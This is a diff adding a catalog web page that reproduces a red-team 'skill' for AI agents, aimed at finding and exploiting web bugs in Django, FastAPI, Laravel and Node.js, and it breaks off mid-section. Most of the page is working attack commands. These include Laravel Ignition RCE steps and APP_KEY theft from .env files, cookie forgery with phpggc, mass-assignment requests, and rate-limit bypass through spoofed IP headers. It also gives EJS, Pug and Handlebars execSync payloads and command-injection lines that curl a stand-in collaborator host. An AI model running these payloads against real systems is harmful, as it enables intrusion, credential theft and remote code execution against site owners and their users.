@@ -1,0 +1,272 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Framework-specific web bug hunting for Django/DRF, FastAPI, Laravel, and Node.js — permission gaps, mass assignment, SSTI, debug surfaces, and prototype pollution. Use when the stack is fingerprinted as one of these fram">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Framework-Specific Hunting (Django, FastAPI, Laravel, Node.js) · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Framework-Specific Hunting (Django, FastAPI, Laravel, Node.js)</h1>
+<p class="lede">Framework-specific web bug hunting for Django/DRF, FastAPI, Laravel, and Node.js — permission gaps, mass assignment, SSTI, debug surfaces, and prototype pollution. Use when the stack is fingerprinted as one of these fram</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-frameworks-2d44221872/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-frameworks-2d44221872-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-frameworks/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-frameworks/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Parameterized consolidation of the former <code>hunt-django</code>, <code>hunt-fastapi</code>, <code>hunt-laravel</code>, and <code>hunt-nodejs</code> skills. Pick the section matching the fingerprinted framework; the techniques inside each section are unchanged.</p><h4>When to Use</h4><ul><li>The target is fingerprinted as Django/DRF (<code>csrftoken</code>, <code>/admin/</code>, DRF browsable API), FastAPI (<code>/docs</code>, 422 <code>detail</code> arrays), Laravel (<code>XSRF-TOKEN</code>/<code>laravel_session</code> cookies, Ignition pages), or Node.js/Express (<code>X-Powered-By</code>, EJS/Pug artifacts).</li><li>You need framework-specific sinks rather than generic API testing.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>jq</code>, <code>python3</code>; framework extras as noted per section (<code>phpggc</code> for Laravel, Node runtime for gadget checks).</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (registration, PATCH loops, uploads, command-execution probes), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><p>Fingerprint first, then jump to the matching section:</p><pre><code class="language-bash">TARGET=&quot;https://target.example&quot;
+curl --max-time 10 -sI &quot;$TARGET&quot; | grep -iE &quot;x-powered-by|set-cookie|server&quot;
+curl --max-time 10 -sk &quot;$TARGET/docs&quot; -o /dev/null -w &quot;fastapi docs: %{http_code}\n&quot;
+curl --max-time 10 -sk &quot;$TARGET/admin/login/&quot; -o /dev/null -w &quot;django admin: %{http_code}\n&quot;
+curl --max-time 10 -sk &quot;$TARGET/ignition/health-check&quot; -o /dev/null -w &quot;laravel ignition: %{http_code}\n&quot;</code></pre><h4>Procedure</h4><p>Read the framework selection table, then follow the phases of the matching section. Every section keeps its own pitfalls and verification notes.</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Framework</th><th scope="col" style="text-align:left">Hunt first</th><th scope="col" style="text-align:left">Hunt second</th></tr></thead><tbody><tr><td style="text-align:left">Django/DRF</td><td style="text-align:left">IDOR via ModelViewSet without object perms</td><td style="text-align:left">SSTI via <code>mark_safe</code></td></tr><tr><td style="text-align:left">FastAPI</td><td style="text-align:left">OpenAPI-mined hidden routes, dependency-injection auth gaps</td><td style="text-align:left">Pydantic extra-field mass assignment</td></tr><tr><td style="text-align:left">Laravel</td><td style="text-align:left">Ignition debug RCE preconditions, <code>.env</code>/<code>APP_KEY</code></td><td style="text-align:left">Eloquent mass assignment</td></tr><tr><td style="text-align:left">Node.js</td><td style="text-align:left">Prototype pollution to RCE</td><td style="text-align:left"><code>trust proxy</code> IP spoofing, SSTI in EJS/Pug</td></tr></tbody></table></div><hr><h4>Django</h4><p>Hunt Django-specific vulnerabilities focusing on Django REST Framework (DRF) permission class gaps, ORM raw query injection, template injection via <code>|safe</code> and <code>mark_safe</code>, and Django admin panel exploitation. Django&#x27;s batteries-included approach creates unique attack surface: admin interface, ORM query building, DRF serializers, Channels WebSockets, and Celery task queues.</p><h5>Quick Detection</h5><pre><code class="language-bash">### Django fingerprinting
+curl --max-time 30 --connect-timeout 10 -skI &quot;https://target.com/admin/login/&quot; | grep -iE &quot;csrftoken|sessionid|django&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com&quot; | grep -Eo &#x27;csrftoken|__debug__|django&#x27;</code></pre><h5>Pitfalls</h5><ul><li><strong>DRF <code>AllowAny</code> ≠ misconfiguration.</strong> Verify the endpoint is supposed to be public before reporting.</li><li><strong>Django admin brute force is heavily logged.</strong> Use with caution on production targets.</li><li><strong>Template injection requires a sink.</strong> Django&#x27;s template engine auto-escapes by default — <code>|safe</code> or <code>mark_safe</code> must be explicitly used.</li><li><strong>SECRET<em>KEY must be actually leaked.</strong> Guessing or brute-forcing SECRET</em>KEY is computationally infeasible.</li></ul><h5>Verification</h5><ol><li>DRF endpoint without <code>IsAuthenticated</code> returns data that should be restricted.</li><li>ORM raw query injection produces a database error or data exfiltration.</li><li>Django admin session cookie decoded successfully reveals user ID and session data.</li><li>Template injection executes JavaScript or reads server files.</li></ol><h5>Related Skills</h5><ul><li><strong><code>hunt-sqli</code></strong> — Django ORM raw query injection chains to full SQL injection.</li><li><strong><code>hunt-ssti</code></strong> — Django template injection via user-controlled template names.</li><li><strong><code>hunt-idor</code></strong> — DRF permission gaps leading to object-level access.</li></ul><hr><h4>FastAPI</h4><p>Hunt FastAPI-specific vulnerabilities in dependency injection authorization gaps, Pydantic model coercion and extra field exploitation, OpenAPI schema mining for hidden endpoints, and ASGI middleware bypasses. FastAPI&#x27;s design — dependency injection for auth, Pydantic for validation, OpenAPI auto-generation — creates unique attack surface distinct from Flask or Django.</p><h5>Quick Detection</h5><pre><code class="language-bash">### FastAPI fingerprinting
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/openapi.json&quot; | jq &#x27;.info.title&#x27; 2&gt;/dev/null
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/docs&quot; -w &quot;%{http_code}\n&quot; -o /dev/null
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/redoc&quot; -w &quot;%{http_code}\n&quot; -o /dev/null</code></pre><h5>Pitfalls</h5><ul><li><strong>Pydantic v2 <code>model_config</code> with <code>extra=&#x27;ignore&#x27;</code> silently drops unknown fields.</strong> Test both Pydantic v1 and v2 behavior.</li><li><strong>OpenAPI schema may be restricted.</strong> If <code>/openapi.json</code> returns 403, try <code>/docs</code> and <code>/redoc</code> which serve the same data.</li><li><strong>FastAPI Depends with <code>Security</code> is NOT the same as <code>Depends</code>.</strong> <code>Security</code> integrates with OpenAPI security schemes — but both can be misconfigured.</li><li><strong>Uvicorn <code>--proxy-headers</code> must be enabled for IP spoofing to work.</strong> Check with <code>X-Forwarded-For</code> — if the server sees your real IP, proxy headers are disabled.</li></ul><h5>Verification</h5><ol><li>OpenAPI schema reveals endpoints not documented in the public API docs.</li><li>An endpoint with <code>Depends(get_current_user)</code> accepts requests without any Authorization header.</li><li>Pydantic type coercion accepts string values for boolean/integer fields and persists them.</li><li>WebSocket endpoint accepts connections without session authentication while the REST equivalent requires it.</li></ol><h5>Related Skills</h5><ul><li><strong><code>hunt-api-misconfig</code></strong> — Broader API configuration issues including Swagger/OpenAPI exposure.</li><li><strong><code>hunt-idor</code></strong> — Object-level authorization gaps in FastAPI path parameters.</li><li><strong><code>source-leak-hunt</code></strong> — Directory and endpoint discovery through OpenAPI schema mining.</li></ul><hr><h4>Laravel</h4><h5>Crown Jewel Targets</h5><p>Laravel debug mode enabled in production = instant RCE via Ignition (CVE-2021-3129).</p><p><strong>Highest-value findings:</strong></p><ul><li><strong>Ignition RCE (CVE-2021-3129)</strong> — <code>APP_DEBUG=true</code> + Laravel &lt; 8.4.2 → <code>/_ignition/execute-solution</code> RCE without auth</li><li><strong>Telescope dashboard</strong> — <code>/telescope</code> exposes full request/response logs, DB queries, Redis commands, scheduled jobs, environment variables</li><li><strong>Horizon dashboard</strong> — <code>/horizon</code> exposes queue job details, failed jobs with full payloads (may contain API keys, PII)</li><li><strong>Signed URL manipulation</strong> — if <code>URL::signedRoute</code> validates wrong params → bypass signed URL → unauthorized actions</li><li><strong>.env exposure</strong> — <code>APP_KEY</code> leaked → decrypt all encrypted cookies → forge session → ATO</li></ul><hr><h5>Phase 1 — Fingerprint Laravel</h5><pre><code class="language-bash">### Laravel-specific indicators
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;laravel_session\|x-powered-by.*php&quot;
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | grep -i &quot;laravel\|Illuminate\|csrf-token&quot;
+
+### Common Laravel paths
+for path in /storage /public /resources &quot;/vendor/laravel&quot; &quot;/.env&quot; &quot;/artisan&quot;; do
+  STATUS=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; &quot;https://$TARGET$path&quot;)
+  [ &quot;$STATUS&quot; != &quot;404&quot; ] &amp;&amp; echo &quot;$path: $STATUS&quot;
+done
+
+### Check error page (trigger 404)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/definitely-does-not-exist-xyz&quot; | grep -i &quot;laravel\|Whoops\|Ignition\|symfony&quot;</code></pre><hr><h5>Phase 2 — Debug Mode &amp; Ignition RCE (CVE-2021-3129)</h5><pre><code class="language-bash">### Step 1: Check if debug mode is enabled (Whoops error page)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/nonexistent&quot; | grep -i &quot;Whoops\|APP_DEBUG\|Ignition&quot;
+
+### If Whoops/Ignition is visible → debug mode ON → test CVE-2021-3129
+
+### Step 2: Check Ignition endpoint
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_ignition/health-check&quot; | head -5
+
+### Step 3: CVE-2021-3129 — Laravel &lt; 8.4.2 RCE via log file manipulation
+### (Requires debug mode + writable storage/logs)
+### Tool: ambionics/laravel-ignition-rce
+git clone https://github.com/ambionics/laravel-ignition-rce /tmp/laravel-rce
+php /tmp/laravel-rce/exploit.php https://$TARGET &quot;id&quot;
+
+### Manual test — send solution request
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/_ignition/execute-solution&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{
+    &quot;solution&quot;: &quot;Facade\\Ignition\\Solutions\\MakeViewVariableOptionalSolution&quot;,
+    &quot;parameters&quot;: {
+      &quot;variableName&quot;: &quot;x&quot;,
+      &quot;viewFile&quot;: &quot;php://filter/write=convert.base64-decode/resource=../storage/logs/laravel.log&quot;
+    }
+  }&#x27;</code></pre><hr><h5>Phase 3 — Laravel Telescope &amp; Horizon</h5><pre><code class="language-bash">### Telescope — request/response logs, DB queries, jobs, cache, events
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/telescope&quot; | grep -i &quot;telescope\|laravel&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/telescope/api/requests&quot; | python3 -m json.tool 2&gt;/dev/null | head -50
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/telescope/api/commands&quot; | python3 -m json.tool 2&gt;/dev/null | head -30
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/telescope/api/redis&quot; | python3 -m json.tool 2&gt;/dev/null | head -30
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/telescope/api/environment&quot; | python3 -m json.tool 2&gt;/dev/null | head -50
+
+### Horizon — queue worker dashboard
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/horizon&quot; | grep -i &quot;horizon\|laravel&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/horizon/api/stats&quot; | python3 -m json.tool 2&gt;/dev/null
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/horizon/api/jobs/failed&quot; | python3 -m json.tool 2&gt;/dev/null | head -50
+### Failed job payloads often contain full request data including auth tokens
+
+### Common paths
+for path in /telescope /telescope/requests /telescope/api /horizon /horizon/api/stats; do
+  STATUS=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; &quot;https://$TARGET$path&quot;)
+  [ &quot;$STATUS&quot; = &quot;200&quot; ] &amp;&amp; echo &quot;[+] ACCESSIBLE: $TARGET$path&quot;
+done</code></pre><hr><h5>Phase 4 — .env File &amp; APP_KEY Exposure</h5><pre><code class="language-bash">### Direct .env access
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/.env&quot; | grep -i &quot;APP_KEY\|DB_PASSWORD\|SECRET\|KEY&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/.env.production&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/.env.backup&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/.env.local&quot;
+
+### If APP_KEY found:
+APP_KEY=&quot;base64:XXXXXXX&quot;
+echo &quot;APP_KEY=$APP_KEY&quot;
+### → Can decrypt all Laravel encrypted cookies
+### → Can forge session cookies → ATO for any user
+
+### Also check
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/storage/logs/laravel.log&quot; | tail -100 | grep -i &quot;exception\|error\|key\|password&quot;</code></pre><hr><h5>Phase 5 — Signed URL Manipulation</h5><pre><code class="language-bash">### Laravel signed URLs contain signature param: ?signature=HASH
+### Find signed URL endpoints
+cat recon/$TARGET/urls.txt | grep &quot;signature=&quot;
+
+### Test: modify a non-signature parameter — should fail validation
+SIGNED_URL=&quot;https://$TARGET/unsubscribe?user=123&amp;email=test@test.com&amp;signature=VALID_SIG&quot;
+
+### Modify user ID → should fail if properly signed
+curl --max-time 30 --connect-timeout 10 -s &quot;${SIGNED_URL/user=123/user=999}&quot;
+
+### Test signature bypass: remove signature entirely
+curl --max-time 30 --connect-timeout 10 -s &quot;${SIGNED_URL/&amp;signature=VALID_SIG/}&quot;
+
+### Test: does the app validate ALL parameters or just some?
+curl --max-time 30 --connect-timeout 10 -s &quot;${SIGNED_URL}&amp;extra=malicious&quot;</code></pre><hr><h5>Phase 6 — Mass Assignment via Eloquent</h5><pre><code class="language-bash">### Laravel Eloquent ORM — if model uses $guarded=[] or $fillable=[] improperly
+### Test: add extra fields to update/create requests
+
+### Profile update
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/profile&quot; \
+  -H &quot;Cookie: laravel_session=SESSION&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;: &quot;Test&quot;, &quot;email&quot;: &quot;test@test.com&quot;, &quot;is_admin&quot;: true, &quot;role&quot;: &quot;admin&quot;}&#x27;
+
+### Registration
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/register&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;: &quot;Test&quot;, &quot;email&quot;: &quot;test@[DOMAIN_EXAMPLE]&quot;, &quot;password&quot;: &quot;test123&quot;, &quot;verified&quot;: true, &quot;admin&quot;: 1}&#x27;</code></pre><hr><h5>Phase 7 — Laravel Cookie Deserialization</h5><pre><code class="language-bash">### If APP_KEY is known, forge a session cookie with malicious serialized payload
+### Uses phpggc gadget chains
+
+### Get the app key
+APP_KEY=$(curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/.env&quot; | grep &quot;^APP_KEY=&quot; | cut -d= -f2)
+
+### Generate payload with phpggc
+php phpggc Laravel/RCE5 system &#x27;id&#x27; | base64
+
+### Sign the cookie with the app key using laravel-cookie-forge script
+### python3 laravel_cookie_forge.py --key &quot;$APP_KEY&quot; --payload &quot;PHPGGC_PAYLOAD&quot;</code></pre><hr><h5>Chain Table</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Laravel finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Debug mode ON</td><td style="text-align:left">CVE-2021-3129 Ignition RCE</td><td style="text-align:left">Critical RCE</td></tr><tr><td style="text-align:left">Telescope accessible</td><td style="text-align:left">Read API keys, DB queries, env vars</td><td style="text-align:left">High - credential theft</td></tr><tr><td style="text-align:left">Horizon accessible</td><td style="text-align:left">Read failed job payloads</td><td style="text-align:left">High - PII/token exfil</td></tr><tr><td style="text-align:left">.env exposed with APP_KEY</td><td style="text-align:left">Forge session cookie → ATO</td><td style="text-align:left">Critical ATO</td></tr><tr><td style="text-align:left">Signed URL bypass</td><td style="text-align:left">Unauthorized actions (unsubscribe any user, etc.)</td><td style="text-align:left">Medium-High</td></tr><tr><td style="text-align:left">Mass assignment</td><td style="text-align:left">Set is_admin=true → privilege escalation</td><td style="text-align:left">Critical</td></tr></tbody></table></div><hr><h5>Verification</h5><p>✅ Ignition RCE: <code>id</code> command output returned in response ✅ Telescope: API responses contain DB queries with credentials or user tokens ✅ APP_KEY: Forged session cookie accepted, returns another user&#x27;s profile ✅ Mass assignment: <code>is_admin: true</code> accepted, account now has admin privileges</p><p><strong>Severity:</strong></p><ul><li>Ignition RCE: Critical</li><li>Telescope/Horizon with sensitive data: High</li><li>.env with APP_KEY: Critical</li><li>Mass assignment to admin: Critical</li></ul><hr><h5>Pitfalls</h5><ul><li><strong>APP<em>KEY exposure without exploit</strong> — knowing the APP</em>KEY enables cookie decryption and signing. Demonstrate forged session cookie or decrypted data.</li><li><strong>Debug mode without sensitive output</strong> — <code>APP_DEBUG=true</code> showing stack traces is Low. Need credentials or secrets in the debug output.</li><li><strong>.env exposure without database credentials</strong> — exposed <code>.env</code> with only <code>APP_NAME=...</code> is informational. Need DB creds, API keys, or secrets.</li><li><strong>Telescope/Horizon without auth</strong> — these tools expose queue/cache/request data. Demonstrate access to sensitive data through them.</li></ul><hr><h4>Node.js</h4><h5>HUNT-NODEJS — Node.js Specific Vulnerabilities</h5><h5>Crown Jewel Targets</h5><p>Prototype Pollution reaching a sink in Node.js backend = Critical RCE.</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>Prototype Pollution → RCE</strong> — <code>__proto__</code> injection via <code>lodash.merge</code> / <code>Object.assign</code> → polluted prototype reaches <code>child_process.exec</code> or <code>vm.runInNewContext</code> sink</li><li><strong>Express trust proxy</strong> — <code>app.set(&#x27;trust proxy&#x27;, true)</code> without validation → attacker sets <code>X-Forwarded-For</code> to bypass IP allowlists or rate limits</li><li><strong>EJS/Pug SSTI</strong> — template engine receives user input → <code>{{= process.mainModule.require(&#x27;child_process&#x27;).execSync(&#x27;id&#x27;) }}</code></li><li><strong><code>child_process</code> injection</strong> — user input interpolated into shell command string → OS command injection</li><li><strong><code>require()</code> path traversal</strong> — attacker-controlled module path → load arbitrary file as JS</li></ul><hr><h5>Attack Surface Signals</h5><pre><code>X-Powered-By: Express           Confirms Express.js
+Node.js in error messages        Runtime detected
+package.json exposed             Dependency list + versions
+/proc/self/environ accessible    Environment variable exfil
+Error stack traces with .js paths  Node.js confirmed
+__proto__ in JSON accepted        Prototype pollution candidate</code></pre><hr><h5>Phase 1 — Fingerprint</h5><pre><code class="language-bash">### Confirm Node.js/Express
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;x-powered-by\|nodejs\|express&quot;
+
+### Check for package.json / node_modules exposure
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/package.json&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/package-lock.json&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/node_modules/.package-lock.json&quot;
+
+### Error-based version detection
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/nonexistent-path-xyz&quot; | grep -i &quot;node\|express\|cannot GET&quot;</code></pre><hr><h5>Phase 2 — Prototype Pollution Detection</h5><pre><code class="language-bash">### JSON body injection — test if __proto__ is accepted
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/merge \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;: {&quot;polluted&quot;: &quot;yes&quot;}}&#x27;
+
+### Constructor prototype
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/settings \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;constructor&quot;: {&quot;prototype&quot;: {&quot;isAdmin&quot;: true}}}&#x27;
+
+### URL query param injection (qs library)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/search?__proto__[polluted]=yes&amp;query=test&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/data?constructor[prototype][admin]=1&quot;
+
+### Confirm pollution: does a subsequent request reflect the polluted key?
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/me&quot; | grep -i &quot;polluted\|isAdmin\|admin&quot;</code></pre><hr><h5>Phase 3 — Prototype Pollution → RCE Chain</h5><pre><code class="language-bash">### If pollution is confirmed, attempt to reach dangerous sinks
+
+### Sink 1: child_process via options.shell pollution
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/update \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{
+    &quot;__proto__&quot;: {
+      &quot;shell&quot;: &quot;node&quot;,
+      &quot;NODE_OPTIONS&quot;: &quot;--require /proc/self/fd/0&quot;,
+      &quot;env&quot;: {&quot;NODE_OPTIONS&quot;: &quot;--inspect=COLLAB_HOST&quot;}
+    }
+  }&#x27;
+
+### Sink 2: lodash template pollution (CVE-2021-23337)
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/render \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;: {&quot;sourceURL&quot;: &quot;\nreturn process.mainModule.require(\&quot;child_process\&quot;).execSync(\&quot;id\&quot;).toString()//&quot;}}&#x27;
+
+### Sink 3: ejs template options pollution
+### If EJS is used for rendering, pollute the `opts.escapeXML` or `opts.outputFunctionName`
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/template \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;: {&quot;outputFunctionName&quot;: &quot;x;process.mainModule.require(\&quot;child_process\&quot;).execSync(\&quot;curl COLLAB_HOST/pp-rce\&quot;);x&quot;}}&#x27;
+
+### OOB confirmation — check Interactsh for callback</code></pre><hr><h5>Phase 4 — Express Trust Proxy Abuse</h5><pre><code class="language-bash">### If Express has trust proxy enabled, X-Forwarded-For is trusted
+### Test: does spoofed IP bypass IP-based rate limiting or allowlist?
+
+### Spoof IP to 127.0.0.1 (localhost bypass)
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/admin/action \
+  -H &quot;X-Forwarded-For: 127.0.0.1&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;action&quot;: &quot;test&quot;}&#x27;
+
+### Spoof to internal IP range
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/internal \
+  -H &quot;X-Forwarded-For: 10.0.0.1&quot; \
+  -H &quot;X-Real-IP: 10.0.0.1&quot;
+
+### Rate limit bypass via rotating fake IPs
+for i in $(seq 1 50); do
+  curl --max-time 30 --connect-timeout 10 -s https://$TARGET/api/login \
+    -H &quot;X-Forwarded-For: 1.2.3.$i&quot; \
+    -d &#x27;{&quot;email&quot;:&quot;admin@test.com&quot;,&quot;password&quot;:&quot;wrong&quot;}&#x27; \
+    -o /dev/null -w &quot;$i: %{http_code}\n&quot;
+done</code></pre><hr><h5>Phase 5 — Template Engine SSTI (EJS / Pug / Handlebars)</h5><pre><code class="language-bash">### EJS SSTI — if user input reaches EJS template context
+### Test basic: &lt;%= 7*7 %&gt; should return 49
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/render \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;template&quot;: &quot;&lt;%= 7*7 %&gt;&quot;}&#x27;
+
+### EJS RCE payload
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/render \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;template&quot;: &quot;&lt;%= process.mainModule.require(\&quot;child_process\&quot;).execSync(\&quot;id\&quot;).toString() %&gt;&quot;}&#x27;
+
+### Pug SSTI
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/render \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;template&quot;: &quot;- var x = root.process\n= x.mainModule.require(\&quot;child_process\&quot;).execSync(\&quot;id\&quot;)&quot;}&#x27;
+
+### Handlebars — prototype pollution via template
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/render \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;template&quot;: &quot;{{#with \&quot;s\&quot; as |string|}}{{#with \&quot;e\&quot;}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub \&quot;constructor\&quot;)}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push \&quot;return process.mainModule.require(childprocess).execSync(id)\&quot;}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}&quot;}&#x27;</code></pre><hr><h5>Phase 6 — child_process Command Injection</h5><pre><code class="language-bash">### Look for endpoints that run shell commands with user input
+### Signals: /api/convert, /api/exec, /api/ping, /api/scan
+
+### Basic injection test
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/ping?host=127.0.0.1;id&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/convert?file=test.pdf;curl+COLLAB_HOST/ci&quot;
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/exec \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;command&quot;: &quot;ls&quot;, &quot;args&quot;: [&quot;&amp;&amp;&quot;, &quot;curl&quot;, &quot;COLLAB_HOST/ci&quot;]}&#x27;
+
+### OOB via DNS
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/dns?host=\$(curl+COLLAB_HOST/dns-ci).example.com&quot;</code></pre><hr><h5>Phase 7 — /proc/self/environ Exfil</h5><pre><code class="language-bash">### If LFI exists on Node.js app, /proc/self/environ leaks env vars
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/file?path=/proc/self/environ&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/read?file=../../../../proc/self/environ&quot;
+
+### Also check:
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/file?path=/proc/self/cmdline&quot;  # full command-line
